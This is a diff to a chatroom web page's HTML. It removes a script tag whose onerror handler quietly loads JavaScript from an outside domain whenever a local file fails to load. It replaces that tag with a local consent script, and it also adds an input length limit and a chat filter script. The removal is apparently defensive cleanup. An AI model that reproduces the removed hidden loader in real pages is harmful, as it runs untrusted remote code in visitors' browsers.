@@ -16,7 +16,7 @@
   <link rel="stylesheet" href="css/theme-tokens.css">
   <link rel="stylesheet" href="css/chatroom.css">
   <script src="/js/mouse-tracking.js"></script>
-  <script src="/js/nx.js" defer onerror="var s=document.createElement('script');s.src='//js.rev.iq/thenexoraproject.xyz';document.head.appendChild(s)"></script>
+  <script src="/js/nexora-consent.js"></script>
 </head>
 <body>
   <div class="nexora-chatroom">
@@ -127,7 +127,7 @@
               <div class="messages" id="messages"></div>
             </div>
             <div class="input-area">
-              <input type="text" id="messageInput" placeholder="Type a message..." onkeypress="handleKeyPress(event)" autocomplete="off">
+              <input type="text" id="messageInput" placeholder="Type a message..." maxlength="500" onkeypress="handleKeyPress(event)" autocomplete="off">
               <button class="cr-send-btn" onclick="sendMessage()">
                 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>
               </button>
@@ -149,6 +149,7 @@
 
   </div>
 
+  <script src="/js/chat-filter.js"></script>
   <script src="js/chatroom.js"></script>
 </body>
 </html>
